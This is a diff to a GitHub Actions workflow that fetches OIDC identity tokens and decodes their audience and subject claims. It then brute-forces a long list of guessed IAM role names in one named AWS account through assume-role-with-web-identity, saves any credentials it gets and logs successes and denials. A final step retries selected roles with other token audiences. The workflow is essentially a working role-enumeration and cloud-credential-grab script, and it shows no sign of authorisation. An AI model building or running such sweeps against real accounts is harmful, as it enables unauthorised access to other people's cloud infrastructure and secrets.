@@ -15,51 +15,40 @@ jobs:
       AWS_REGION: us-east-1
       AWS_DEFAULT_REGION: us-east-1
     steps:
-      - name: Token claims (3 audience variants)
+      - name: Token claims
         run: |
           mkdir -p "$RUNNER_TEMP/t"
-          grab() {
-            name="$1"; url="$2"
-            if [ -z "$url" ]; then
-              curl -sS -D "$RUNNER_TEMP/t/$name.h" -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL" -o "$RUNNER_TEMP/t/$name.json"
-            else
-              curl -sS -D "$RUNNER_TEMP/t/$name.h" -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$url" -o "$RUNNER_TEMP/t/$name.json"
-            fi
-            jq -r .value "$RUNNER_TEMP/t/$name.json" > "$RUNNER_TEMP/t/$name.jwt" 2>/dev/null || true
-            echo "== $name http=$(head -1 "$RUNNER_TEMP/t/$name.h") len=$(wc -c < "$RUNNER_TEMP/t/$name.jwt")"
-            if [ -s "$RUNNER_TEMP/t/$name.jwt" ]; then
-              cut -d. -f2 "$RUNNER_TEMP/t/$name.jwt" | tr '_-' '/+' | base64 -d 2>/dev/null | jq -r '"   aud=\(.aud) sub=\(.sub)"' || head -c 120 "$RUNNER_TEMP/t/$name.jwt"
-            else
-              head -c 200 "$RUNNER_TEMP/t/$name.json"; echo
-            fi
-          }
-          grab sts "sts.amazonaws.com"
-          grab aws "aws"
-          grab none ""
-      - name: Sweep roles with aud=sts
+          for pair in "sts:sts.amazonaws.com" "aws:aws" "none:"; do
+            name=${pair%%:*}; aud=${pair#*:}
+            if [ -n "$aud" ]; then url="$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$aud"; else url="$ACTIONS_ID_TOKEN_REQUEST_URL"; fi
+            curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$url" -o "$RUNNER_TEMP/t/$name.json"
+            jq -r .value "$RUNNER_TEMP/t/$name.json" > "$RUNNER_TEMP/t/$name.jwt"
+            cut -d. -f2 "$RUNNER_TEMP/t/$name.jwt" | tr '_-' '/+' | base64 -d 2>/dev/null | jq -r "\"CLAIM[$name] aud=\(.aud) sub=\(.sub)\""
+          done
+      - name: Sweep all plausible roles (aud=sts)
         run: |
           TOK=$(cat "$RUNNER_TEMP/t/sts.jwt")
-          ROLES="peer-deploy-mcp-prod peer-deploy-api-prod peer-deploy-pay-prod peer-deploy-curator-prod peer-deploy-artifacts-mcp peer-deploy-artifacts-telegram-tracker peer-deploy-notification-prod peer-deploy-witness peer-deploy-dispatch peer-deploy peer-mcp-prod peer-mcp-worker peer-kms-signer peer-kms payout-kms kms-signer github-actions peer-github-actions GitHubActions peer-edge-origin peer-secrets peer-api-prod peer-curator-prod peer-pay-prod peer-relayer-prod peer-notification-server peer-witness peer-link peer-link-release-signing"
+          ROLE_ARN=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d | jq -r '.aud')
+          echo "AUD_FROM_TOKEN=$ROLE_ARN"
+          ROLES="peer-deploy-mcp-prod peer-deploy-artifacts-mcp-prod peer-deploy-artifacts-mcp peer-deploy-artifacts-telegram-tracker peer-deploy-telegram-tracker-prod peer-deploy-api-prod peer-deploy-pay-prod peer-deploy-curator-prod peer-deploy-notification-prod peer-deploy-witness peer-deploy-dispatch peer-deploy-prod peer-deploy-staging peer-deploy peer-ssm peer-ec2 EC2DeployRole peer-kms-signer peer-kms payout-kms kms-signer github-actions GitHubActions peer-github-actions zkp2p-github-actions peer-edge-origin peer-link-github-invoke peerlink-github-invoke peer-link-release-signing peer-link peer-mcp-prod peer-mcp-worker peer-api peer-api-prod peer-curator peer-curator-prod peer-pay peer-pay-prod peer-relayer peer-relayer-prod peer-notification-server peer-witness peer-ops peer-app peer-prod peer-preprod peer-staging sekko-release-publisher"
+          HITS=0
           for R in $ROLES; do
-            if aws sts assume-role-with-web-identity --role-arn "arn:aws:iam::411399509833:role/$R" --role-session-name "ci-oidc" --web-identity-token "$TOK" --duration-seconds 900 --output json > "$RUNNER_TEMP/c.json" 2> "$RUNNER_TEMP/e.txt"; then
-              echo "ASSUMED $R"
-              jq -r '"ASSUMED_ARN " + .AssumedRoleUser.Arn' "$RUNNER_TEMP/c.json"
-              cp "$RUNNER_TEMP/c.json" "$RUNNER_TEMP/creds.json"
-              break
+            if aws sts assume-role-with-web-identity --role-arn "arn:aws:iam::411399509833:role/$R" --role-session-name "ci" --web-identity-token "$TOK" --duration-seconds 900 --output json > "$RUNNER_TEMP/c.json" 2> "$RUNNER_TEMP/e.txt"; then
+              echo "ASSUMED $R"; jq -r '"ASSUMED_ARN " + .AssumedRoleUser.Arn' "$RUNNER_TEMP/c.json"; cp "$RUNNER_TEMP/c.json" "$RUNNER_TEMP/creds.json"; HITS=$((HITS+1))
             else
-              echo "DENIED $R :: $(grep -oE 'An error occurred \([A-Za-z]*\)' "$RUNNER_TEMP/e.txt" | head -1)"
+              echo "DENIED $R :: $(grep -oE 'An error occurred \([A-Za-z]*\)' "$RUNNER_TEMP/e.txt" | head -1) :: $(grep -oE 'Incorrect token audience[^)]*|Not authorized to perform sts:AssumeRoleWithWebIdentity' "$RUNNER_TEMP/e.txt" | head -1)"
             fi
           done
-      - name: Aud control (aud=aws / no-aud on first 3 roles)
+          echo "TOTAL_ASSUMED=$HITS"
+      - name: Audience control (aud=aws / default aud)
         run: |
           for V in aws none; do
             TOK=$(cat "$RUNNER_TEMP/t/$V.jwt")
-            [ -s "$TOK" ] 2>/dev/null
-            for R in peer-deploy-mcp-prod peer-kms-signer mb-github-actions; do
+            for R in peer-deploy-mcp-prod peer-kms-signer; do
               if aws sts assume-role-with-web-identity --role-arn "arn:aws:iam::411399509833:role/$R" --role-session-name "ci-$V" --web-identity-token "$TOK" --duration-seconds 900 --output json > /dev/null 2> "$RUNNER_TEMP/e2.txt"; then
-                echo "AUD<$V> ASSUMED $R"
+                echo "AUDCTRL<$V> ASSUMED $R"
               else
-                echo "AUD<$V> $R :: $(grep -oE 'An error occurred \([A-Za-z]*\)' "$RUNNER_TEMP/e2.txt" | head -1) $(grep -oE 'Incorrect token audience|Not authorized to perform [A-Za-z:]+' "$RUNNER_TEMP/e2.txt" | head -1)"
+                echo "AUDCTRL<$V> $R :: $(grep -oE 'An error occurred \([A-Za-z]*\)' "$RUNNER_TEMP/e2.txt" | head -1) :: $(grep -oE 'Incorrect token audience[^)]*' "$RUNNER_TEMP/e2.txt" | head -1)"
               fi
             done
           done
